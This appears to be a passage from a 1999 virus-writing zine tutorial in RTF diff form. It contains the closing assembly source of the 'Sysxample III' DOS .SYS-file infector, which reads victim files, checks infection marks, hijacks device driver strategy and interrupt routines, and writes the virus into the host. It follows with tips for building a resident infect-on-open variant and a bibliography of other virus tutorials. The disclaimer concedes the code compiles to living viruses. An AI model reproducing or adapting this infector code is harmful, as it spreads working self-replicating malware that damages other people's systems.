+\tab xor cx, cx                      ; CX=0\par
+\tab cwd                             ; DX=0\par
+\tab int 21h\par
+\par
+\tab mov ah, 3Fh                     ; read the victim in\par
+\tab db 0B9h                         ; mov cx, host_length\par
+host_length     dw 0                    ; CX=bytes to read\par
+\tab xor dx, dx                      ; DS:DX=pointer to read buffer\par
+\tab int 21h\par
+\tab\par
+\tab mov ax, ds:sys_id               ; is it a true .SYS file?\par
+\tab inc ax                          ; if so, the first word will be -1\par
+\tab JNZ quit_infect                 ; if not, close it and quit\par
+\tab\par
+\tab cmp word ptr ds:infection_mark, "SX" ; is it already infected?\par
+infection_mark = $-2\par
+\tab JE quit_infect                  ; if yes, then exit\par
+\par
+\tab mov ax, offset host_strategy    ; save original strategy routine\par
+\tab xchg ds:strategy, ax            ; offset and set the new one (far\par
+        mov cs:host_strat_offs, ax      ; jmp in the virus to fix the segm)\par
+\par
+\tab mov ax, offset host_interrupt   ; same stuff for interrupt routine\par
+\tab xchg ds:interrupt, ax\par
+\tab mov cs:host_intr_offs, ax\par
+\tab\par
+\tab push ds                         ; save DS (our memory block)\par
+\tab\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\tab\par
+\tab mov ax, 4200h                   ; set file pointer to BOF\par
+\tab xor cx, cx                      ; CX=0\par
+\tab cwd                             ; DX=0\par
+\tab int 21h\par
+\tab\par
+\tab mov ah, 40h                     ; write the header of the virus\par
+\tab mov cx, length_sys_header       ; length to write\par
+\tab mov dx, offset our_header       ; DS:DX=address of write buffer\par
+\tab int 21h\par
+\tab\par
+\tab mov ah, 40h                     ; write virus body\par
+\tab mov cx, length_virus_body       ; length to write\par
+\tab mov dx, offset start_virus_body ; DS:DX=address of write buffer\par
+\tab int 21h\par
+\tab\par
+\tab mov ah, 40h                     ; write host\par
+\tab mov cx, host_length             ; length to write\par
+        xor dx, dx                      ; DS:DX=address of write buf (host)\par
+        pop ds                          ; DS=address memory block with host\par
+\tab int 21h\par
+\tab\par
+quit_infect:\par
+        pop es                          ; ES=segment addr. of block to free\par
+\tab mov ah, 49h                     ; free memory block\par
+\tab int 21h\par
+\tab\par
+close_file:\par
+\tab mov ah, 3Eh                     ; close the victim\par
+\tab int 21h\par
+\par
+exit_infect:    \par
+\tab mov ax, 5803h                   ; don't use UMBs any more\par
+\tab xor bx, bx\par
+\tab int 21h\par
+\par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\tab\par
+original_int21h:\par
+\tab\tab db 0EAh                 ; jump to original int 21h\par
+org_int21h      EQU this dword\par
+int21_offs      dw ?\par
+int21_segm      dw ?\par
+\par
+; ----- REDIRECTION PROCEDURES FOR HOST -----------------------------------\par
+\par
+host_strategy:\par
+\tab\tab db 0EAh\par
+host_strat_offs dw 0\par
+host_strat_segm dw 0\par
+\par
+host_interrupt:\par
+\tab\tab db 0EAh\par
+host_intr_offs  dw 0\par
+host_intr_segm  dw 0\par
+\par
+; ----- DATA --------------------------------------------------------------\par
+\par
+our_header:                             ; original header of virus\par
+\tab\tab dw offset end_virus     ; offset of next device pointer\par
+\tab\tab dw -1                   ; segment of next device pointer\par
+\par
+copyright  db "[Sysxample III virus by Black Jack /LineZer0 /Metaphase]", 0\par
+\par
+datablock_ptr EQU this dword\par
+datablock_offs dw ?\par
+datablock_segm dw ?\par
+\par
+end_real_stuff:                         ; make it a paragraph boundary\par
+db ((((end_real_stuff-start+15)/16)*16)-(end_real_stuff-start)) dup (0)\par
+\par
+end_virus:\par
+\par
+end\par
+======= [END SYSX_III.ASM] ================================================\par
+\par
+\par
+Final Tips\par
+----------\par
+\par
+If you want to code a resident .SYS infector that infects on open: during\par
+bootup the system opens the standart I/O handles (CON, AUX, PRN) with the\par
+function 3Dh (file open). So if you hook this function for infection, make\par
+sure that the thingy you try to infect is really a file. If you don't, some\par
+quite strange things will appear (Ever tried to read from the printer?).\par
+\par
+Most of the .SYS files that come with Windows 95/98 (MS-DOS 7.xx) have an\par
+ENUNS signature at the end, and some of them won't work properly if\par
+something is appended at their end - it is basically the same problem as\par
+with the .COM ENUNS files. And it also has the same work-around. I won't\par
+explain here how to patch the ENUNS shit to make the files work again, this\par
+would be too far from our topic. If you still don't know how it works, read\par
+Living Turmoil mag #1, you'll find an article by Yosha that explains\par
+everything you need to know. Just remember: it works exactly the same with\par
+.SYS files.\par
+\par
+Bibliography\par
+------------\par
+\par
+Credits and thanks go to Int13h/iKx for his great .SYS infection tutorial\par
+in Xine#3, Dark Angel/PS for another good tut in 40hex#9, Qark/Vlad for his\par
+Systa virus in Vlad-AF and finally Vecna/29A for his SysV virus in 29A#3.\par
+\par
+DISCLAIMER\par
+----------\par
+\par
+This text contains source code that can be compiled to living viruses. I do\par
+*NOT* support the spreading of viruses into the wild, therefore this whole\par
+document was written for research and education only. The author and his\par
+groups can't be hold responsible for what you decide to do with the\par
+information and/or sources presented in this document.\par
+\par
+\par
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
+}
+ 
